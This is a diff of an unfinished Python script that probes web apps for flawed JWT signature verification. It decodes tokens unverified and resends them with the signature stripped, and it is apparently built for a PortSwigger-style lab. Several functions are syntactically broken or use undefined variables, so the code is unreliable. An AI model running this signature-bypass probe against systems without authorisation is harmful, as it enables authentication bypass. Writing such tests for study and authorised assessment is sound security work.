@@ -1,6 +1,7 @@
 import re
 import json
 import sys
+from urllib import response
 import requests
 import ast
 import base64
@@ -8,11 +9,15 @@ import jwt
 
 #----------------GLOBAL VARIABLES------------------
 
+validRequestStatus = None
 validRequestContentLength = None
+
 decodedHeader = None
 decodedPayload = None
+
 JWTparameterName = None
 JWT = None
+
 HEADERSdictionary = None
 URL = None
 
@@ -48,23 +53,73 @@ def makeHeadersADictionary():
 
 def decodeJWT (undecodedJWT):
     
-    global decodedHeader
-    global decodedPayload
+    global decodedHeader, decodedPayload
     decodedHeader = jwt.get_unverified_header(undecodedJWT) 
     decodedPayload = jwt.decode(undecodedJWT, options={"verify_signature": False})
 
 
-def makeJWTADictionry(_JWTparameterName, _JWT):
+def makeJWTADictionry(_JWTparameterName = None, _JWT = None):
+
+    if _JWTparameterName is None:
+        _JWTparameterName = JWTparameterName
+
+    if _JWT is None:
+        _JWT = JWT
+
     JWTdictionary = {
         _JWTparameterName: _JWT
     }
     return JWTdictionary
 
 
+def doHTTP(_cookies, _callerFunction, _url=None, _headers=None):
+
+    global URL, HEADERSdictionary
+
+    if _url is None:
+        _url = URL
+    if _headers is None:
+        _headers = HEADERSdictionary
+    
+    response = requests.get(_url, headers=_headers, cookies=_cookies)
+
+    print(f"Caller Function: {_callerFunction}")
+    print(f"Status Code: {response.status_code}")
+    print(f"Content-Length: {len(response.content)}")
+    return response
+
+def checkValidStatusAndLenght():
+
+    global validRequestStatus, validRequestContentLength, URL, 
+    makeJWTADictionry()
+    response = response = requests.get(URL, headers=_headers, cookies=_cookies)
+
+
+def testFlawedSignatureVerification(_JWTparameterName=None, _JWT=None):
+
+    global JWT, JWTparameterName, validRequestContentLength, validRequestStatus
+
+    if _JWTparameterName is None:
+        _JWTparameterName = JWTparameterName
+
+    if _JWT is None:
+        _JWT = JWT
+
+    slicedJWT = re.split("\.", _JWT)
+    cookiesToSend = slicedJWT[0] + '.' + slicedJWT[1] + '.'
+    response=doHTTP(makeJWTADictionry(_JWTparameterName, cookiesToSend), "testFlawedSignatureVerification")
+
+
+def startExecution():
+    takeUserInput()
+    makeHeadersADictionary()
+    makeJWTADictionry()
+    checkValidStatusAndLenght()
+    testFlawedSignatureVerification()
+    
 #----------------SPLITTING AND DECODING JWT PARAMETERS---------------
 
 #slicedJWT = re.split("\.", JWT)
-
 #header = slicedJWT[0]
 #payload = slicedJWT[1]
 #signature = slicedJWT[2]
@@ -87,9 +142,3 @@ def makeJWTADictionry(_JWTparameterName, _JWT):
 
 #eyJraWQiOiJhMTQ4YzI1Ny0xYTRiLTQwNmUtYThiMy1mYmM3ZDIxNDc3OGIiLCJhbGciOiJSUzI1NiJ9.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc2ODA3MjYzNiwic3ViIjoid2llbmVyIn0.PE5x13nk6jLm1dtZOpka8sXlEYEJi1m2VtQBkY6gQSOOLaD90kuIAAfRi-zwUj4Z4Rg2CoNR0oaFNY95orkaePdbRNpRlrdYLyhd-xR9WHdAI7Li7fCW7-NiPt8Isa94JJiIK2hHDn9xqekl_1k8cH_YjV-pNqql6rIPRvrSA81ZoUUuJ4Jvh54xFepFyPvPfyXfFC2K-reWVTB85zHPgvk3jVmOyQmLzwOz1Df1ZFFbYH-uxmg7BMQ2OQ1ZxuUtFrffOdEpzwep4Ky5mO2DqRsHLAykXosvqLedaZYBBrASjM0TW_ks_vP-VpjvRQYAz1Ol_1rUChXQ2qYt0PspXg
 
-
-
-
-#--------------------------------------------------------
-#--------------------------------------------------------
-#--------------------------------------------------------
